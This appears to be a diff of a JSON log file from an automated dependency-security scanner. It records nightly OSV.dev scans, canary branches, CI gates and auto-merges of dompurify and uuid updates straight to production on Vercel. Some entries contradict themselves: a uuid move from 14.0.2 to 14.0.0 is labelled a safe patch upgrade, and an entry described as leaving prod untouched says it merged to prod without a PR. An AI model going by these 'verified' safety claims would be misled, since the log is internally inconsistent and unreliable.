+          "detail": "Prod ('main') dalına doğrudan dokunulmadan tüm güvenli paketler 'security/batch-canary-elly-admin' dalında toplandı (3.4.18 -> 3.5.0, MINOR_VERIFY)."
+        },
+        {
+          "stage": "DEPENDENCY_COMPAT",
+          "label": "2. Breaking-Change & Peer Uyumluluk Kontrolü",
+          "status": "PASSED",
+          "detail": "package.json sözdizimi, peer-dependency ve SemVer (MINOR_VERIFY) uyumluluğu doğrulandı; 'dompurify@3.5.0' uyumlu."
+        },
+        {
+          "stage": "BUILD_AND_TEST",
+          "label": "3. Derleme, Type-Check & Test Kapısı",
+          "status": "PASSED",
+          "detail": "'bun run lint && bun run type-check && bun run test:ci' (Breaking-Change, Type-Check, Lint & Build kontrolü) hatasız tamamlandı (EXIT 0)."
+        },
+        {
+          "stage": "SMOKE_HEALTH_CHECK",
+          "label": "4. Site Çalışabilirlik & OSV Smoke Kontrolü",
+          "status": "PASSED",
+          "detail": "OSV.dev canlı sorgusunda 'dompurify@3.5.0' için 0 aktif zafiyet doğrulandı; site çalışma (smoke) kontrolü başarılı."
+        },
+        {
+          "stage": "AUTO_MERGE_DEPLOY",
+          "label": "5. Tek Seferde Prod ('main') Merge & Deploy",
+          "status": "PASSED",
+          "detail": "Breaking-change ve site kontrolleri hatasız geçti -> Ayrı PR açılmadan 'security/batch-canary-elly-admin' tek seferde 'main' (prod) dalına birleştirildi ve Vercel deploy tetiklendi."
+        }
+      ],
+      "logs": [
+        "[1. Ön Rapor 20:30] Otonom taramada dompurify@3.4.18 için CVE-2026-144292 tespit edildi",
+        "[2. Canary Doğrulama] İzole doğrulama (security/batch-canary-elly-admin) içinde package.json üzerinde dompurify -> 3.5.0 safe versiyonuna çekildi",
+        "[3. CI/CD & Test Kapısı] bun run lint && bun run type-check && bun run test:ci (MINOR_VERIFY: Minor Sürüm Güncellemesi (3.4.18 → 3.5.0): Geriye dönük uyumlu (SemVer), Type-Check & Build doğrulaması sonrası güvenle uygulanır.) -> PASSED (EXIT 0)",
+        "[4. Toplu Auto-Commit & Deploy] Hatasız geçti; 'huseyindol/elly-admin-panel' için tek toplu commit ile 'main' dalına işlendi ve Vercel CD hattı tetiklendi",
+        "[5. Final Rapor] CI/CD sonrası ikinci OSV.dev doğrulama taraması tamamlandı: dompurify@3.5.0 üzerinde kalan zafiyet = 0 (TEMİZ)"
+      ]
+    },
     {
       "id": "cron-rem-1796322191524-dwwo",
       "projectId": "elly-tenant",
@@ -2676,30 +2796,6 @@
         "[3. CI/CD & Test Kapısı] bun run lint && bun run type-check && bun run format:check (SAFE_PATCH: Güvenli Patch Güncellemesi (0.8.1 → 0.8.2): Aynı Major.Minor sürüm içinde hata/güvenlik yaması; API kırılması yaratmaz.) -> PASSED (EXIT 0)",
         "[4. Toplu Auto-Commit & Deploy] Hatasız geçti; 'huseyindol/huseyindolcom' için tek toplu commit ile 'main' dalına işlendi ve Vercel CD hattı tetiklendi",
         "[5. Final Rapor] CI/CD sonrası ikinci OSV.dev doğrulama taraması tamamlandı: websocket-driver@0.8.2 üzerinde kalan zafiyet = 0 (TEMİZ)"
-      ]
-    },
-    {
-      "id": "cron-peer-1796322189669-iuf0",
-      "projectId": "elly-admin",
-      "projectName": "elly-admin",
-      "timestamp": "2026-12-03T18:23:09.669Z",
-      "packageName": "uuid",
-      "fromVersion": "14.0.2",
-      "toSafeVersion": "14.0.0",
-      "upgradeRisk": "SAFE_PATCH",
-      "cveIds": [
-        "PEER-SYNC"
-      ],
-      "verifyStatus": "PASSED",
-      "deployStatus": "AUTO_MERGED_DEPLOYED",
-      "deployTarget": "Vercel",
-      "commitRef": "fix(security): sync lockstep peer uuid from 14.0.2 to 14.0.0",
-      "canaryBranch": "security/batch-canary-elly-admin",
-      "autoMergedToMain": true,
-      "logs": [
-        "[LockstepPeerSync] uuid kardeş paket ailesi uyumluluğu için 14.0.2 -> 14.0.0 sürümüne yükseltildi",
-        "[SemVerGuard] SAFE_PATCH: Güvenli Patch Güncellemesi (14.0.2 → 14.0.0): Aynı Major.Minor sürüm içinde hata/güvenlik yaması; API kırılması yaratmaz.",
-        "[AtomicLockfile] package.json ve bun.lock/package-lock.json tek atomik commit ile güncellendi"
       ]
     },
     {
@@ -5010,6 +5106,135 @@
     }
   ],
   "scanHistory": [
+    {
+      "id": "scan-run-1796408599490-y40w",
+      "timestamp": "2026-12-04T18:23:19.489Z",
+      "dateKey": "2026-12-04",
+      "trigger": "SCHEDULED_CRON",
+      "triggerLabel": "Her Akşam 20:30 Otonom Günlük Tarama (Cron)",
+      "outcome": "ISSUES_FOUND_AND_FIXED",
+      "verdictTitle": "2 Zafiyet Bulundu · 3 Paket Güvenli Sürüme Yükseltildi (0 Açık Sorun Kaldı)",
+      "dailyNote": "Tarama sırasında 2 güvenlik bulgusu tespit edildi ve 3 paket izole Canary doğrulamasından geçirilerek güvenli sürümlerine yükseltildi. Şu anda açık sorun bulunmuyor.",
+      "notes": [
+        "4 proje (238 bağımlılık paketi) canlı OSV.dev ve GitHub Advisory veritabanlarına karşı tarandı.",
+        "🛠️ elly-admin (npm): 1 zafiyet tespit edildi, 2 paket güvenli sürüme yükseltildi [uuid (14.0.2 → 14.0.0), dompurify (3.4.18 → 3.5.0)] — kalan açık zafiyet: 0.",
+        "🛠️ elly-tenant (huseyindolcom) (npm): 1 zafiyet tespit edildi, 1 paket güvenli sürüme yükseltildi [dompurify (3.4.18 → 3.5.0)] — kalan açık zafiyet: 0.",
+        "✅ elly-backend (Maven): 30 paket kontrol edildi — sorun çıkmadı (0 aktif zafiyet).",
+        "✅ elly-mobile-app (Pub): 16 paket kontrol edildi — sorun çıkmadı (0 aktif zafiyet)."
+      ],
+      "scannedProjectsCount": 4,
+      "totalPackagesScanned": 238,
+      "detectedVulnCount": 2,
+      "detectedPackageCount": 2,
+      "fixedPackageCount": 3,
+      "remainingVulnCount": 0,
+      "projectSummaries": [
+        {
+          "projectId": "elly-admin",
+          "projectName": "elly-admin",
+          "ecosystem": "npm",
+          "totalPackages": 87,
+          "detectedVulnCount": 1,
+          "fixedPackageCount": 2,
+          "remainingVulnCount": 0,
+          "status": "FIXED"
+        },
+        {
+          "projectId": "elly-tenant",
+          "projectName": "elly-tenant (huseyindolcom)",
+          "ecosystem": "npm",
+          "totalPackages": 105,
+          "detectedVulnCount": 1,
+          "fixedPackageCount": 1,
+          "remainingVulnCount": 0,
+          "status": "FIXED"
+        },
+        {
+          "projectId": "elly-backend",
+          "projectName": "elly-backend",
+          "ecosystem": "Maven",
+          "totalPackages": 30,
+          "detectedVulnCount": 0,
+          "fixedPackageCount": 0,
+          "remainingVulnCount": 0,
+          "status": "CLEAN"
+        },
+        {
+          "projectId": "elly-mobile-app",
+          "projectName": "elly-mobile-app",
+          "ecosystem": "Pub",
+          "totalPackages": 16,
+          "detectedVulnCount": 0,
+          "fixedPackageCount": 0,
+          "remainingVulnCount": 0,
+          "status": "CLEAN"
+        }
+      ],
+      "findings": [
+        {
+          "projectId": "elly-admin",
+          "projectName": "elly-admin",
+          "packageName": "dompurify",
+          "installedVersion": "3.4.18",
+          "recommendedSafeVersion": "3.5.0",
+          "cveIds": [
+            "CVE-2026-144292"
+          ],
+          "severity": "HIGH",
+          "fixedInThisRun": true
+        },
+        {
+          "projectId": "elly-tenant",
+          "projectName": "elly-tenant (huseyindolcom)",
+          "packageName": "dompurify",
+          "installedVersion": "3.4.18",
+          "recommendedSafeVersion": "3.5.0",
+          "cveIds": [
+            "CVE-2026-144292"
+          ],
+          "severity": "HIGH",
+          "fixedInThisRun": true
+        }
+      ],
+      "fixes": [
+        {
+          "projectId": "elly-tenant",
+          "projectName": "elly-tenant (huseyindolcom)",
+          "packageName": "dompurify",
+          "fromVersion": "3.4.18",
+          "toSafeVersion": "3.5.0",
+          "cveIds": [
+            "CVE-2026-144292"
+          ],
+          "commitRef": "fix(security): auto-merge verified dompurify from 3.4.18 to 3.5.0",
+          "deployStatus": "AUTO_MERGED_DEPLOYED"
+        },
+        {
+          "projectId": "elly-admin",
+          "projectName": "elly-admin",
+          "packageName": "uuid",
+          "fromVersion": "14.0.2",
+          "toSafeVersion": "14.0.0",
+          "cveIds": [
+            "PEER-SYNC"
+          ],
+          "commitRef": "fix(security): sync lockstep peer uuid from 14.0.2 to 14.0.0",
+          "deployStatus": "AUTO_MERGED_DEPLOYED"
+        },
+        {
+          "projectId": "elly-admin",
+          "projectName": "elly-admin",
+          "packageName": "dompurify",
+          "fromVersion": "3.4.18",
+          "toSafeVersion": "3.5.0",
+          "cveIds": [
+            "CVE-2026-144292"
+          ],
+          "commitRef": "fix(security): auto-merge verified dompurify from 3.4.18 to 3.5.0",
+          "deployStatus": "AUTO_MERGED_DEPLOYED"
+        }
+      ]
+    },
     {
       "id": "scan-run-1796324361827-0jpj",
       "timestamp": "2026-12-03T18:59:21.827Z",
